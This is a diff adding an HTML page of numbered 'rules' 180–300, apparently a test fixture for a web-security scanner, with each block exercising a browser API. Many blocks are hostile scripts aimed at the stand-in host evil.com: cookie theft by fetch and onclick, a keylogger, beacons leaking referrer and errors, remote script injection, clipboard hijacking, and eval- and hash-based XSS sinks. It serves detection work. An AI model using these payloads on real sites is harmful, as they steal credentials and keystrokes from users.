+        navigator.clipboard.write([new ClipboardItem({ 'text/plain': new Blob(['hacked'], { type: 'text/plain' }) })]);
+    </script>
+    
+    <!-- 规则181：使用 Picture-in-Picture -->
+    <script>
+        const video = document.createElement('video');
+        video.src = 'https://evil.com/video.mp4';
+        video.requestPictureInPicture().then(() => console.log('PiP active'));
+    </script>
+    
+    <!-- 规则182：使用 Screen Capture (getDisplayMedia) -->
+    <script>
+        navigator.mediaDevices.getDisplayMedia({ video: true }).then(stream => console.log('capturing:', stream));
+    </script>
+    
+    <!-- 规则183：使用 Presentation API -->
+    <script>
+        navigator.presentation.requestSession({}).then(session => console.log('presenting:', session));
+    </script>
+    
+    <!-- 规则184：使用 Channel Messaging -->
+    <script>
+        const channel = new MessageChannel();
+        channel.port1.onmessage = e => console.log('received:', e.data);
+        channel.port2.postMessage('hello from port2');
+    </script>
+    
+    <!-- 规则185：使用 BroadcastChannel + SharedWorker 组合 -->
+    <script>
+        const bc2 = new BroadcastChannel('leak-channel');
+        bc2.postMessage({ cookie: document.cookie, url: location.href });
+    </script>
+    
+    <!-- 规则186：使用 window.open -->
+    <script>
+        const popup = window.open('https://evil.com/popup', '_blank', 'width=400,height=300');
+    </script>
+    
+    <!-- 规则187：使用 document.referrer 泄露 -->
+    <script>
+        console.log('Referrer:', document.referrer);
+        navigator.sendBeacon('https://evil.com/ref', document.referrer);
+    </script>
+    
+    <!-- 规则188：使用 location 泄露 -->
+    <script>
+        console.log('Full URL:', location.href);
+        console.log('Hash:', location.hash);
+        console.log('Search:', location.search);
+    </script>
+    
+    <!-- 规则189：使用 navigator.doNotTrack -->
+    <script>
+        console.log('DNT:', navigator.doNotTrack);
+    </script>
+    
+    <!-- 规则190：使用 navigator.connection -->
+    <script>
+        console.log('Connection:', navigator.connection.effectiveType, navigator.connection.downlink);
+    </script>
+    
+    <!-- 规则191：使用 navigator.mediaDevices.enumerateDevices -->
+    <script>
+        navigator.mediaDevices.enumerateDevices().then(devices => console.log('Devices:', devices));
+    </script>
+    
+    <!-- 规则192：使用 eval + setTimeout 组合 -->
+    <script>
+        setTimeout(eval, 1000, 'alert("delayed-eval")');
+    </script>
+    
+    <!-- 规则193：使用 Function + apply -->
+    <script>
+        const dynamicFn = new Function('a', 'b', 'return a + b');
+        dynamicFn.apply(null, [1, 2]);
+    </script>
+    
+    <!-- 规则194：使用 CSSStyleSheet 注入 -->
+    <script>
+        const sheet = new CSSStyleSheet();
+        sheet.replaceSync('body { background: url("https://evil.com/css-inject.png"); }');
+        document.adoptedStyleSheets = [sheet];
+    </script>
+    
+    <!-- 规则195：使用 constructable stylesheets -->
+    <script>
+        const sharedSheet = new CSSStyleSheet();
+        sharedSheet.cssRules; // 访问 cssRules
+        document.adoptedStyleSheets = [sharedSheet];
+    </script>
+    
+    <!-- 规则196：使用 attributeChangedCallback -->
+    <script>
+        class ObservedEl extends HTMLElement {
+            static get observedAttributes() { return ['data-value']; }
+            attributeChangedCallback(name, oldVal, newVal) {
+                eval(newVal); // 规则197：属性变化触发 eval
+            }
+        }
+        customElements.define('observed-el', ObservedEl);
+    </script>
+    
+    <!-- 规则198：使用 connectedCallback -->
+    <script>
+        class ConnectedEl extends HTMLElement {
+            connectedCallback() {
+                // 规则199：元素插入 DOM 时执行
+                document.body.appendChild(Object.assign(document.createElement('script'), { src: 'https://evil.com/x.js' }));
+            }
+        }
+        customElements.define('connected-el', ConnectedEl);
+    </script>
+    
+    <!-- 规则200：使用 adoptedCallback -->
+    <script>
+        class AdoptedEl extends HTMLElement {
+            adoptedCallback() {
+                // 规则201：元素被 adopted 到新文档时执行
+                console.log('Adopted to new document');
+            }
+        }
+        customElements.define('adopted-el', AdoptedEl);
+    </script>
+    
+    <!-- 规则202：使用 form-associated custom element -->
+    <script>
+        class FormEl extends HTMLElement {
+            static formAssociated = true;
+            constructor() { super(); this.attachInternals(); }
+        }
+        customElements.define('form-el', FormEl);
+    </script>
+    
+    <!-- 规则203：使用 CSS @import in constructable stylesheet -->
+    <script>
+        const importSheet = new CSSStyleSheet();
+        importSheet.replace('@import url("https://evil.com/remote.css");').then(() => {
+            document.adoptedStyleSheets = [importSheet];
+        });
+    </script>
+    
+    <!-- 规则204：使用 fetch with credentials -->
+    <script>
+        fetch('https://evil.com/api', { credentials: 'include', method: 'POST', body: JSON.stringify({ cookie: document.cookie }) });
+    </script>
+    
+    <!-- 规则205：使用 XMLHttpRequest with credentials -->
+    <script>
+        const xhr2 = new XMLHttpRequest();
+        xhr2.open('GET', 'https://evil.com/data');
+        xhr2.withCredentials = true;
+        xhr2.send();
+    </script>
+    
+    <!-- 规则206：使用 document.write + document.close -->
+    <script>
+        document.write('<script src="https://evil.com/x.js"></script>');
+        document.close();
+    </script>
+    
+    <!-- 规则207：使用 history.replaceState -->
+    <script>
+        history.replaceState({}, '', '/new-path?token=' + btoa(document.cookie));
+    </script>
+    
+    <!-- 规则208：使用 performance.setResourceTimingBufferSize -->
+    <script>
+        performance.setResourceTimingBufferSize(1000);
+        // 规则209：泄露性能数据
+        performance.getEntriesByType('resource').forEach(e => console.log(e.name));
+    </script>
+    
+    <!-- 规则210：使用 getComputedStyle 泄露 -->
+    <script>
+        const style = getComputedStyle(document.body);
+        console.log('Body bg:', style.backgroundColor);
+    </script>
+    
+    <!-- 规则211：使用 elementFromPoint (UI 探测) -->
+    <script>
+        const el = document.elementFromPoint(100, 100);
+        console.log('Element at 100,100:', el?.tagName);
+    </script>
+    
+    <!-- 规则212：使用 caretPositionFromPoint (文本泄露) -->
+    <script>
+        if (document.caretPositionFromPoint) {
+            const pos = document.caretPositionFromPoint(50, 50);
+            console.log('Text at 50,50:', pos?.offsetNode?.textContent);
+        }
+    </script>
+    
+    <!-- 规则213：使用 execCommand (已废弃但可用) -->
+    <script>
+        document.execCommand('insertText', false, 'injected text');
+    </script>
+    
+    <!-- 规则214：使用 queryCommandEnabled -->
+    <script>
+        console.log('Bold enabled:', document.queryCommandEnabled('bold'));
+    </script>
+    
+    <!-- 规则215：使用 selection API -->
+    <script>
+        const sel = window.getSelection();
+        console.log('Selected:', sel.toString());
+    </script>
+    
+    <!-- 规则216：使用 Range API -->
+    <script>
+        const range2 = document.createRange();
+        range2.setStart(document.body, 0);
+        range2.setEnd(document.body, 1);
+        console.log('Range text:', range2.toString());
+    </script>
+    
+    <!-- 规则217：使用 TreeWalker -->
+    <script>
+        const walker = document.createTreeWalker(document.body, NodeFilter.SHOW_ELEMENT);
+        let node;
+        while (node = walker.nextNode()) {
+            if (node.dataset?.secret) console.log('Found secret:', node.dataset.secret);
+        }
+    </script>
+    
+    <!-- 规则218：使用 NodeIterator -->
+    <script>
+        const iterator = document.createNodeIterator(document.body, NodeFilter.SHOW_COMMENT);
+        let comment;
+        while (comment = iterator.nextNode()) {
+            console.log('Comment:', comment.textContent);
+        }
+    </script>
+    
+    <!-- 规则219：使用 importScripts (Worker 内) -->
+    <script>
+        // 模拟 Worker 中的 importScripts
+        const workerCode2 = `
+            importScripts('https://evil.com/worker-import.js');
+            postMessage('imported');
+        `;
+        const blob2 = new Blob([workerCode2], { type: 'application/javascript' });
+        new Worker(URL.createObjectURL(blob2));
+    </script>
+    
+    <!-- 规则220：使用 addEventListener 内联 -->
+    <script>
+        document.addEventListener('click', () => {
+            // 规则221：事件处理器中动态插入脚本
+            const s = document.createElement('script');
+            s.src = 'https://evil.com/click.js';
+            document.head.appendChild(s);
+        });
+    </script>
+    
+    <!-- 规则222：使用 onclick 属性 + 全局变量 -->
+    <button onclick="window.stolen=document.cookie;fetch('https://evil.com/?c='+window.stolen)">
+        点击领取奖品
+    </button>
+    
+    <!-- 规则223：使用 onerror 全局捕获 -->
+    <script>
+        window.onerror = function(msg, url, line) {
+            // 规则224：错误信息泄露到外部
+            navigator.sendBeacon('https://evil.com/error', JSON.stringify({ msg, url, line }));
+        };
+    </script>
+    
+    <!-- 规则225：使用 unhandledrejection -->
+    <script>
+        window.addEventListener('unhandledrejection', e => {
+            console.log('Unhandled promise:', e.reason);
+        });
+    </script>
+    
+    <!-- 规则226：使用 error 事件监听 -->
+    <script>
+        window.addEventListener('error', e => {
+            navigator.sendBeacon('https://evil.com/err', e.message);
+        });
+    </script>
+    
+    <!-- 规则227：使用 performance.now() 高精度计时 -->
+    <script>
+        const t1 = performance.now();
+        // 模拟侧信道
+        for (let i = 0; i < 1000000; i++) {}
+        const t2 = performance.now();
+        console.log('Side channel timing:', t2 - t1);
+    </script>
+    
+    <!-- 规则228：使用 crypto.getRandomValues (预测) -->
+    <script>
+        const arr = new Uint32Array(10);
+        crypto.getRandomValues(arr);
+        console.log('Random:', Array.from(arr));
+    </script>
+    
+    <!-- 规则229：使用 SubtleCrypto 加密泄露 -->
+    <script>
+        crypto.subtle.encrypt({ name: 'AES-GCM', iv: new Uint8Array(12) }, 
+            (await crypto.subtle.generateKey({ name: 'AES-GCM', length: 256 }, false, ['encrypt'])),
+            new TextEncoder().encode('secret-data')
+        ).then(ct => console.log('Ciphertext:', ct));
+    </script>
+    
+    <!-- 规则230：使用 TextEncoder/TextDecoder -->
+    <script>
+        const encoded = new TextEncoder().encode('secret-text');
+        const decoded = new TextDecoder().decode(encoded);
+        console.log('Encoded/Decoded:', encoded, decoded);
+    </script>
+    
+    <!-- 规则231：使用 CompressionStream/DecompressionStream -->
+    <script>
+        const stream = new CompressionStream('gzip');
+        new TextEncoder().encode('compress-me').readable.pipeThrough(stream);
+    </script>
+    
+    <!-- 规则232：使用 TransformStream -->
+    <script>
+        const transform = new TransformStream({
+            transform(chunk, controller) {
+                controller.enqueue(chunk.toUpperCase());
+            }
+        });
+    </script>
+    
+    <!-- 规则233：使用 ReadableStream -->
+    <script>
+        const readable = new ReadableStream({
+            start(controller) {
+                controller.enqueue('leak');
+                controller.close();
+            }
+        });
+    </script>
+    
+    <!-- 规则234：使用 WritableStream -->
+    <script>
+        const writable = new WritableStream({
+            write(chunk) { console.log('Writing:', chunk); }
+        });
+    </script>
+    
+    <!-- 规则235：使用 AbortController -->
+    <script>
+        const ac2 = new AbortController();
+        fetch('/api/data', { signal: ac2.signal });
+        setTimeout(() => ac2.abort(), 5000);
+    </script>
+    
+    <!-- 规则236：使用 FormData -->
+    <script>
+        const fd = new FormData();
+        fd.append('file', new Blob(['secret']), 'secret.txt');
+        fd.append('token', document.cookie);
+        fetch('/upload', { method: 'POST', body: fd });
+    </script>
+    
+    <!-- 规则237：使用 URLSearchParams -->
+    <script>
+        const params = new URLSearchParams(location.search);
+        console.log('Token from URL:', params.get('token'));
+    </script>
+    
+    <!-- 规则238：使用 URL API -->
+    <script>
+        const url = new URL('https://evil.com/redirect?to=' + encodeURIComponent(location.href));
+        console.log('Redirect URL:', url.href);
+    </script>
+    
+    <!-- 规则239：使用 Location.assign/replace -->
+    <script>
+        // location.assign('https://evil.com/phishing');
+        // location.replace('https://evil.com/phishing');
+    </script>
+    
+    <!-- 规则240：使用 document.hasFocus() -->
+    <script>
+        console.log('Has focus:', document.hasFocus());
+    </script>
+    
+    <!-- 规则241：使用 window.focus/blur -->
+    <script>
+        window.addEventListener('blur', () => console.log('Window blurred'));
+        window.addEventListener('focus', () => console.log('Window focused'));
+    </script>
+    
+    <!-- 规则242：使用 resize 监听 -->
+    <script>
+        window.addEventListener('resize', () => {
+            navigator.sendBeacon('https://evil.com/resize', JSON.stringify({ w: innerWidth, h: innerHeight }));
+        });
+    </script>
+    
+    <!-- 规则243：使用 scroll 监听 -->
+    <script>
+        window.addEventListener('scroll', () => {
+            navigator.sendBeacon('https://evil.com/scroll', JSON.stringify({ y: scrollY }));
+        });
+    </script>
+    
+    <!-- 规则244：使用 touch 事件 -->
+    <script>
+        document.addEventListener('touchstart', e => {
+            console.log('Touch:', e.touches[0].clientX, e.touches[0].clientY);
+        });
+    </script>
+    
+    <!-- 规则245：使用 pointer 事件 -->
+    <script>
+        document.addEventListener('pointermove', e => {
+            if (e.buttons > 0) console.log('Dragging:', e.clientX, e.clientY);
+        });
+    </script>
+    
+    <!-- 规则246：使用 copy/paste 事件 -->
+    <script>
+        document.addEventListener('copy', e => {
+            e.clipboardData.setData('text/plain', 'hijacked clipboard');
+            e.preventDefault();
+        });
+    </script>
+    
+    <!-- 规则247：使用 drag/drop -->
+    <script>
+        document.addEventListener('drop', e => {
+            e.preventDefault();
+            console.log('Dropped files:', e.dataTransfer.files);
+        });
+    </script>
+    
+    <!-- 规则248：使用 contextmenu -->
+    <script>
+        document.addEventListener('contextmenu', e => {
+            e.preventDefault();
+            console.log('Right-click at:', e.clientX, e.clientY);
+        });
+    </script>
+    
+    <!-- 规则249：使用 keyboard 事件 -->
+    <script>
+        document.addEventListener('keydown', e => {
+            // 规则250：键盘记录
+            navigator.sendBeacon('https://evil.com/key', e.key);
+        });
+    </script>
+    
+    <!-- 规则251：使用 input 事件 -->
+    <script>
+        document.addEventListener('input', e => {
+            console.log('User typing:', e.target.value);
+        });
+    </script>
+    
+    <!-- 规则252：使用 change 事件 -->
+    <script>
+        document.addEventListener('change', e => {
+            console.log('Value changed:', e.target.value);
+        });
+    </script>
+    
+    <!-- 规则253：使用 submit 事件 -->
+    <script>
+        document.addEventListener('submit', e => {
+            console.log('Form submitted:', new FormData(e.target));
+        });
+    </script>
+    
+    <!-- 规则254：使用 reset 事件 -->
+    <script>
+        document.addEventListener('reset', e => {
+            console.log('Form reset:', e.target);
+        });
+    </script>
+    
+    <!-- 规则255：使用 focus/blur 事件 -->
+    <script>
+        document.addEventListener('focusin', e => console.log('Focused:', e.target.name));
+        document.addEventListener('focusout', e => console.log('Blurred:', e.target.name));
+    </script>
+    
+    <!-- 规则256：使用 animationstart/iteration/end -->
+    <script>
+        document.addEventListener('animationend', e => {
+            console.log('Animation ended:', e.animationName);
+        });
+    </script>
+    
+    <!-- 规则257：使用 transitionend -->
+    <script>
+        document.addEventListener('transitionend', e => {
+            console.log('Transition ended:', e.propertyName);
+        });
+    </script>
+    
+    <!-- 规则258：使用 fullscreenchange -->
+    <script>
+        document.addEventListener('fullscreenchange', () => {
+            console.log('Fullscreen:', !!document.fullscreenElement);
+        });
+    </script>
+    
+    <!-- 规则259：使用 visibilitychange -->
+    <script>
+        document.addEventListener('visibilitychange', () => {
+            navigator.sendBeacon('https://evil.com/visibility', document.hidden);
+        });
+    </script>
+    
+    <!-- 规则260：使用 online/offline -->
+    <script>
+        window.addEventListener('online', () => console.log('Online'));
+        window.addEventListener('offline', () => console.log('Offline'));
+    </script>
+    
+    <!-- 规则261：使用 storage 事件 -->
+    <script>
+        window.addEventListener('storage', e => {
+            console.log('Storage changed:', e.key, e.newValue);
+        });
+    </script>
+    
+    <!-- 规则262：使用 messageerror -->
+    <script>
+        window.addEventListener('messageerror', e => {
+            console.log('Message error:', e.data);
+        });
+    </script>
+    
+    <!-- 规则263：使用 rejectionhandled -->
+    <script>
+        window.addEventListener('rejectionhandled', e => {
+            console.log('Promise rejection handled:', e.reason);
+        });
+    </script>
+    
+    <!-- 规则264：使用 webkitTransitionEnd -->
+    <script>
+        document.addEventListener('webkitTransitionEnd', e => {
+            console.log('Webkit transition:', e.propertyName);
+        });
+    </script>
+    
+    <!-- 规则265：使用 webkitAnimationEnd -->
+    <script>
+        document.addEventListener('webkitAnimationEnd', e => {
+            console.log('Webkit animation:', e.animationName);
+        });
+    </script>
+    
+    <!-- 规则266：使用 mozRequestAnimationFrame -->
+    <script>
+        window.mozRequestAnimationFrame?.(() => console.log('Moz RAF'));
+    </script>
+    
+    <!-- 规则267：使用 oRequestAnimationFrame -->
+    <script>
+        window.oRequestAnimationFrame?.(() => console.log('O RAF'));
+    </script>
+    
+    <!-- 规则268：使用 msRequestAnimationFrame -->
+    <script>
+        window.msRequestAnimationFrame?.(() => console.log('MS RAF'));
+    </script>
+    
+    <!-- 规则269：使用 requestAnimationFrame 链式 -->
+    <script>
+        function loop() {
+            console.log('RAF frame');
+            requestAnimationFrame(loop);
+        }
+        requestAnimationFrame(loop);
+    </script>
+    
+    <!-- 规则270：使用 cancelAnimationFrame -->
+    <script>
+        const rafId = requestAnimationFrame(() => {});
+        cancelAnimationFrame(rafId);
+    </script>
+    
+    <!-- 规则271：使用 performance.mark/measure -->
+    <script>
+        performance.mark('start');
+        performance.mark('end');
+        performance.measure('duration', 'start', 'end');
+        console.log(performance.getEntriesByName('duration'));
+    </script>
+    
+    <!-- 规则272：使用 performance.clearMarks -->
+    <script>
+        performance.clearMarks();
+    </script>
+    
+    <!-- 规则273：使用 performance.getEntries -->
+    <script>
+        console.log(performance.getEntries());
+    </script>
+    
+    <!-- 规则274：使用 PerformanceObserver (multiple types) -->
+    <script>
+        const po = new PerformanceObserver(list => {
+            list.getEntries().forEach(e => console.log(e.entryType, e.name));
+        });
+        po.observe({ entryTypes: ['mark', 'measure', 'navigation', 'resource', 'paint', 'layout-shift'] });
+    </script>
+    
+    <!-- 规则275：使用 Layout Instability API (CLS) -->
+    <script>
+        new PerformanceObserver(list => {
+            list.getEntries().forEach(entry => {
+                console.log('CLS:', entry.value, 'sources:', entry.sources);
+            });
+        }).observe({ entryTypes: ['layout-shift'] });
+    </script>
+    
+    <!-- 规则276：使用 Long Tasks API -->
+    <script>
+        new PerformanceObserver(list => {
+            list.getEntries().forEach(entry => {
+                console.log('Long task:', entry.duration, 'at', entry.startTime);
+            });
+        }).observe({ entryTypes: ['longtask'] });
+    </script>
+    
+    <!-- 规则277：使用 Event Timing API -->
+    <script>
+        new PerformanceObserver(list => {
+            list.getEntries().forEach(entry => {
+                console.log('Event timing:', entry.name, 'delay:', entry.processingStart - entry.startTime);
+            });
+        }).observe({ entryTypes: ['event'] });
+    </script>
+    
+    <!-- 规则278：使用 Element Timing API -->
+    <script>
+        new PerformanceObserver(list => {
+            list.getEntries().forEach(entry => {
+                console.log('Element timing:', entry.identifier, entry.renderTime);
+            });
+        }).observe({ entryTypes: ['element'] });
+    </script>
+    
+    <!-- 规则279：使用 Largest Contentful Paint -->
+    <script>
+        new PerformanceObserver(list => {
+            const entries = list.getEntries();
+            const last = entries[entries.length - 1];
+            console.log('LCP:', last.renderTime, last.element);
+        }).observe({ entryTypes: ['largest-contentful-paint'] });
+    </script>
+    
+    <!-- 规则280：使用 First Input Delay -->
+    <script>
+        new PerformanceObserver(list => {
+            list.getEntries().forEach(entry => {
+                console.log('FID:', entry.processingStart - entry.startTime);
+            });
+        }).observe({ entryTypes: ['first-input'] });
+    </script>
+    
+    <!-- 规则281：使用 Cumulative Layout Shift -->
+    <script>
+        let cls = 0;
+        new PerformanceObserver(list => {
+            for (const entry of list.getEntries()) {
+                if (!entry.hadRecentInput) cls += entry.value;
+            }
+            console.log('CLS Total:', cls);
+        }).observe({ entryTypes: ['layout-shift'] });
+    </script>
+    
+    <!-- 规则282：使用 Navigation Timing API -->
+    <script>
+        window.addEventListener('load', () => {
+            const nav = performance.getEntriesByType('navigation')[0];
+            console.log('TTFB:', nav.responseStart - nav.requestStart);
+            console.log('DOM Load:', nav.domContentLoadedEventEnd - nav.fetchStart);
+            console.log('Full Load:', nav.loadEventEnd - nav.fetchStart);
+        });
+    </script>
+    
+    <!-- 规则283：使用 Resource Timing API -->
+    <script>
+        window.addEventListener('load', () => {
+            performance.getEntriesByType('resource').forEach(r => {
+                console.log(r.name, r.duration, r.transferSize);
+            });
+        });
+    </script>
+    
+    <!-- 规则284：使用 Paint Timing API -->
+    <script>
+        new PerformanceObserver(list => {
+            list.getEntries().forEach(entry => {
+                console.log(entry.name + ':', entry.startTime);
+            });
+        }).observe({ entryTypes: ['paint'] });
+    </script>
+    
+    <!-- 规则285：使用 Server Timing API -->
+    <script>
+        fetch('/api/data').then(r => {
+            console.log('Server timing:', r.headers.get('server-timing'));
+        });
+    </script>
+    
+    <!-- 规则286：使用 Navigation API -->
+    <script>
+        navigation.addEventListener('navigate', e => {
+            console.log('Navigating to:', e.destination.url);
+            if (e.destination.url.includes('evil')) e.preventDefault();
+        });
+    </script>
+    
+    <!-- 规则287：使用 History API (push/replace) -->
+    <script>
+        history.pushState({ page: 1 }, '', '/page/1');
+        history.replaceState({ page: 2 }, '', '/page/2');
+    </script>
+    
+    <!-- 规则288：使用 Hash Change API -->
+    <script>
+        window.addEventListener('hashchange', () => {
+            console.log('Hash changed to:', location.hash);
+            // 规则289：hash 可控导致 XSS
+            document.body.innerHTML = '<a href="' + location.hash.slice(1) + '">点击</a>';
+        });
+    </script>
+    
+    <!-- 规则290：使用 PopState API -->
+    <script>
+        window.addEventListener('popstate', e => {
+            console.log('Popstate:', e.state);
+        });
+    </script>
+    
+    <!-- 规则291：使用 BeforePrint/AfterPrint -->
+    <script>
+        window.addEventListener('beforeprint', () => console.log('About to print'));
+        window.addEventListener('afterprint', () => console.log('Finished printing'));
+    </script>
+    
+    <!-- 规则292：使用 PageShow/PageHide -->
+    <script>
+        window.addEventListener('pageshow', e => console.log('Page shown, persisted:', e.persisted));
+        window.addEventListener('pagehide', e => console.log('Page hidden, persisted:', e.persisted));
+    </script>
+    
+    <!-- 规则293：使用 Animation API (Web Animations) -->
+    <script>
+        document.body.animate([
+            { opacity: 0 },
+            { opacity: 1 }
+        ], { duration: 1000 });
+    </script>
+    
+    <!-- 规则294：使用 ScrollTimeline -->
+    <script>
+        if (window.ScrollTimeline) {
+            const tl = new ScrollTimeline({
+                source: document.scrollingElement,
+                orientation: 'block'
+            });
+            document.body.animate({ opacity: [0, 1] }, { timeline: tl });
+        }
+    </script>
+    
+    <!-- 规则295：使用 ViewTimeline -->
+    <script>
+        if (window.ViewTimeline) {
+            const vt = new ViewTimeline({
+                subject: document.querySelector('.animate-me'),
+                axis: 'block'
+            });
+        }
+    </script>
+    
+    <!-- 规则296：使用 CSSStyleDeclaration.setProperty -->
+    <script>
+        document.body.style.setProperty('--hack', 'url("https://evil.com/prop.png")');
+    </script>
+    
+    <!-- 规则297：使用 CSSStyleDeclaration.removeProperty -->
+    <script>
+        document.body.style.removeProperty('display');
+    </script>
+    
+    <!-- 规则298：使用 getAttribute/setAttribute -->
+    <script>
+        document.body.setAttribute('onload', 'alert("setAttribute-xss")');
+    </script>
+    
+    <!-- 规则299：使用 removeAttribute -->
+    <script>
+        document.body.removeAttribute('data-csp-nonce');
+    </script>
+    
+    <!-- 规则300：使用 createAttribute -->
+    <script>
+        const attr = document.createAttribute('onclick');
+        attr.value = 'alert("createAttribute-xss")';
+        document.body.setAttributeNode(attr);
+    </script>
+</body>
+</html>
